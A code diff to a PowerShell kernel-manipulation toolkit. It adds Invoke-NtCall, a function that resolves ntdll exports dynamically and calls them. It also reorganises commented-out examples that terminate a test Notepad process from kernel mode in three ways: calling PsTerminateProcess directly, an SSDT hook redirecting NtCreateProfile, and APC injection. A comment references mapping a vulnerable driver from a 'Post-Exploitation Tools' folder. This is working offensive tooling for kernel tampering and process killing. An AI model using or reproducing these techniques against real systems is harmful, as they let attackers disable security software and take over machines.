@@ -1700,6 +1700,121 @@ function Resolve-VaToModule {
     }
     return "Unknown"
 }
+function Invoke-NtCall {
+    param(
+        [string]$Dll = 'ntdll.dll',
+        [Parameter(Mandatory=$true)]
+        [string]$Function,
+        [Int64[]]$Values = @(),
+        [Int64]$Rva = -1,
+        [ValidateSet('Int64','Int32','Int8')][string]$Return = 'Int64'
+    )
+
+    try {
+        $Module = [AppDomain]::CurrentDomain.GetAssemblies() | ? { $_.ManifestModule.ScopeName -eq "NtApi" } | select -Last 1
+        $NTApi = $Module.GetTypes()[0]
+    }
+    catch {
+        $Module = [AppDomain]::CurrentDomain.DefineDynamicAssembly("null", 1).DefineDynamicModule("NtApi", $False).DefineType("null")
+        @(
+            @('null','null',[int],@()),
+            @('LdrGetDllHandle',        'ntdll.dll',[int],@([IntPtr],[IntPtr],[IntPtr],[IntPtr].MakeByRefType())),
+            @('LdrGetProcedureAddress', 'ntdll.dll',[int],@([IntPtr],[IntPtr],[UInt32],[IntPtr].MakeByRefType()))
+        ) | % {
+            $Module.DefinePInvokeMethod(($_[0]),($_[1]),22,1,[Type]($_[2]),[Type[]]($_[3]),1,3).SetImplementationFlags(128)
+        }
+        $NTApi = $Module.CreateType()
+    }
+
+    if (-not ([PSTypeName]'NtH').Type) {
+        Add-Type @'
+using System;
+using System.Runtime.InteropServices;
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF0();
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF1(long a);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF2(long a,long b);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF3(long a,long b,long c);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF4(long a,long b,long c,long d);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF5(long a,long b,long c,long d,long e);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF6(long a,long b,long c,long d,long e,long f);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF7(long a,long b,long c,long d,long e,long f,long g);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF8(long a,long b,long c,long d,long e,long f,long g,long h);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF9(long a,long b,long c,long d,long e,long f,long g,long h,long i);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF10(long a,long b,long c,long d,long e,long f,long g,long h,long i,long j);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF11(long a,long b,long c,long d,long e,long f,long g,long h,long i,long j,long k);
+[UnmanagedFunctionPointer(CallingConvention.StdCall)] public delegate long NtF12(long a,long b,long c,long d,long e,long f,long g,long h,long i,long j,long k,long l);
+public static class NtH {}
+'@
+    }
+
+    $n = $Values.Length
+    if ($n -gt 12) { throw "Max 12 params, got $n" }
+
+    # LdrGetDllHandle — UNICODE_STRING
+    $bp = [IntPtr]::Zero; $us = [IntPtr]::Zero
+    try {
+        $db = [Text.Encoding]::Unicode.GetBytes($Dll)
+        $bp = [Marshal]::AllocHGlobal($db.Length+2); [Marshal]::Copy($db,0,$bp,$db.Length); [Marshal]::WriteInt16($bp,$db.Length,0)
+        $us = Set-IntPtr -Size 16 -TypeSize ([Int16],[Int16],[Int32],[Int64]) -Values ([Int16]$db.Length,[Int16]($db.Length+2),0,$bp.ToInt64())
+        $base = [IntPtr]::Zero
+        [void]$NTApi::LdrGetDllHandle([IntPtr]::Zero,[IntPtr]::Zero,$us,[ref]$base)
+    }
+    finally {
+        if ($us -ne [IntPtr]::Zero) { [Marshal]::FreeHGlobal($us) }
+        if ($bp -ne [IntPtr]::Zero) { [Marshal]::FreeHGlobal($bp) }
+    }
+    if ($base -eq [IntPtr]::Zero) { throw "DLL '$Dll' not loaded." }
+
+    if ($Rva -ge 0) {
+        $p = [IntPtr]($base.ToInt64() + $Rva)
+    }
+    else {
+        # LdrGetProcedureAddress — ANSI_STRING
+        $fp = [IntPtr]::Zero; $as = [IntPtr]::Zero
+        try {
+            $fb = [Text.Encoding]::ASCII.GetBytes($Function)
+            $fp = [Marshal]::AllocHGlobal($fb.Length+1); [Marshal]::Copy($fb,0,$fp,$fb.Length); [Marshal]::WriteByte($fp,$fb.Length,0)
+            $as = Set-IntPtr -Size 16 -TypeSize ([Int16],[Int16],[Int32],[Int64]) -Values ([Int16]$fb.Length,[Int16]($fb.Length+1),0,$fp.ToInt64())
+            $p = [IntPtr]::Zero
+            [void]$NTApi::LdrGetProcedureAddress($base,$as,0,[ref]$p)
+        }
+        finally {
+            if ($as -ne [IntPtr]::Zero) { [Marshal]::FreeHGlobal($as) }
+            if ($fp -ne [IntPtr]::Zero) { [Marshal]::FreeHGlobal($fp) }
+        }
+        if ($p -eq [IntPtr]::Zero) {
+            $rva = Resolve-SymbolRva -BinaryPath "C:\Windows\System32\$Dll" -FunctionName $Function
+            if ($rva -gt 0) { $p = [IntPtr]($base.ToInt64() + $rva) }
+            else { throw "Export '$Function' not found in '$Dll', symbol lookup failed." }
+        }
+    }
+
+    $d = [Marshal]::GetDelegateForFunctionPointer(
+        $p, @([NtF0],[NtF1],[NtF2],[NtF3],[NtF4],[NtF5],[NtF6],[NtF7],[NtF8],[NtF9],[NtF10],[NtF11],[NtF12])[$n]
+    )
+
+    $r = switch ($n) {
+        0  { $d.Invoke() }
+        1  { $d.Invoke($Values[0]) }
+        2  { $d.Invoke($Values[0],$Values[1]) }
+        3  { $d.Invoke($Values[0],$Values[1],$Values[2]) }
+        4  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3]) }
+        5  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4]) }
+        6  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5]) }
+        7  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6]) }
+        8  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7]) }
+        9  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7],$Values[8]) }
+        10 { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7],$Values[8],$Values[9]) }
+        11 { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7],$Values[8],$Values[9],$Values[10]) }
+        12 { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7],$Values[8],$Values[9],$Values[10],$Values[11]) }
+    }
+
+    switch ($Return) {
+        'Int64' { $r }
+        'Int32' { [BitConverter]::ToInt32([BitConverter]::GetBytes([Int64]($r -band 0xFFFFFFFF)), 0) }
+        'Int8'  { [Byte]($r -band 0xFF) }
+    }
+}
 #endregion
 #region Internal
 function Read-KernelSafe {
@@ -7182,6 +7297,50 @@ try {
     
     # Job here
 
+    $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
+    $ntBase = [Int64]$ntMod.ImageBase
+
+    # Terminate test Notepad process via PsTerminateProcess
+    <#
+    $psRva  = Resolve-SymbolRva -FunctionName PsTerminateProcess
+    $ntBase = (Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
+    $proc   = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru
+    $eProc  = (Get-ProcessEprocess -Handle $hFile -ProcessId $proc.Id).EprocessAddress
+    if ($ntBase -ne 0 -and $eProc -ne 0) {
+      $funcVA  = [Int64]$ntBase + [Int64]$psRva
+      $callRes = Invoke-KernelFunctionAtVa -Handle $hFile -FunctionVA $funcVA -Args @([Int64]$eProc, 0L)
+      Write-Host ("  [+] Call VA        : Ret 0x{0:X} | {1}" -f $callRes.ReturnValue, $callRes.Status.NTSTATUS)
+    }
+    #>
+
+    # Terminate test Notepad process via SsdtHook
+    <#
+    $ProcID = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru |
+        Select-Object -ExpandProperty Id
+    $eProc = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID |
+        Select-Object -ExpandProperty EprocessAddress
+    $ctx = Set-SsdtHook -Handle $hFile `
+        -Hook "NtCreateProfile" `
+        -FuncName PsTerminateProcess `
+        -Resolve Symbol `
+        -Index 2
+    Invoke-NtCall `
+        -Dll ntdll.dll `
+        -Function NtCreateProfile `
+        -Values @($eProc, 0L) `
+        -Return Int64
+    Set-SsdtHook -Remove -Context $ctx
+    #>
+
+    # Execute arbitrary kernel function via APC injection
+    <#
+    $ProcID = Start-Process Notepad -PassThru | select -ExpandProperty Id
+    $FuncVA = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'PsTerminateProcess')
+    $eProc  = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID | select -ExpandProperty EprocessAddress
+    $Params = $([Int64]$eProc, 0L)
+    Inject-ThreadApc -Handle $hFile -ProcessId $ProcID -FunctionVA $FuncVA -Args $Params
+    #>
+
     # Read Firmware tables
     #Format-FirmwareTables -Handle $hFile
     
@@ -7190,10 +7349,6 @@ try {
     
     # Enum Callbacks
     #Enum-Callback -Handle $hFile -Type Process
-
-    # VA-PA Helpers
-    $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
-    $ntBase = [Int64]$ntMod.ImageBase
 
     # self-mapped PTE walk
     #Resolve-VaToPa -Handle $hFile -Va $ntBase #-Log
@@ -7219,13 +7374,6 @@ try {
     # Get Thread Info For Specific Process
     #Get-ThreadInfo -Handle $hFile -ProcessID $PID -Format
 
-    # Execute arbitrary kernel function via APC injection into target process thread
-    #$ProcID = Start-Process Notepad -PassThru | select -ExpandProperty Id
-    #$FuncVA = $ntBase + [Int64](Resolve-SymbolRva -FunctionName 'PsTerminateProcess')
-    #$eProc  = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID | select -ExpandProperty EprocessAddress
-    #$Params = $([Int64]$eProc, 0L)
-    #Inject-ThreadApc -Handle $hFile -ProcessId $ProcID -FunctionVA $FuncVA -Args $Params
-
     # Parse object directory
     # Parse-ObjectDirectory -Handle $hFile
 
@@ -7246,32 +7394,6 @@ try {
 
     # Manual driver mapping (AdvCare)
     # Map-Driver -handle $hFile -DriverPath "D:\Software\MS Tools Pack\Post-Exploitation Tools\BYOVD\AdvCare.sys" -DriverName AdvCare -DeviceName AdvCare -DevicePrefix Device
-
-    # Terminate test Notepad process via PsTerminateProcess
-    # $psTerminate = Resolve-SymbolRva -FunctionName PsTerminateProcess
-    # $ntBase      = (Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
-    # $proc        = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru
-    # $eProc       = (Get-ProcessEprocess -Handle $hFile -ProcessId $proc.Id).EprocessAddress
-    # if ($ntBase -ne 0 -and $eProc -ne 0) {
-    #     $funcVA  = [Int64]$ntBase + [Int64]$psTerminate
-    #     $callRes = Invoke-KernelFunctionAtVa -Handle $hFile -FunctionVA $funcVA -Args @([Int64]$eProc, 0L)
-    #     Write-Host ("  [+] Call VA        : Ret 0x{0:X} | {1}" -f $callRes.ReturnValue, $callRes.Status.NTSTATUS)
-    # }
-
-    #$ProcID = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru |
-    #    Select-Object -ExpandProperty Id
-    #$eProc = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID |
-    #    Select-Object -ExpandProperty EprocessAddress
-    #$ctx = Set-SsdtHook -Handle $hFile `
-    #    -Hook "NtCreateProfile" `
-    #    -FuncName PsTerminateProcess `
-    #    -Resolve Symbol `
-    #    -Index 2
-    #$res = Invoke-UnmanagedMethod -Dll ntdll.dll `
-    #    -Function NtCreateProfile `
-    #    -Values @($eProc, 0L) `
-    #    -Return int64
-    #Set-SsdtHook -Remove -Context $ctx
 }
 finally {
   Release-IntPtr $hFile -Method NtHandle
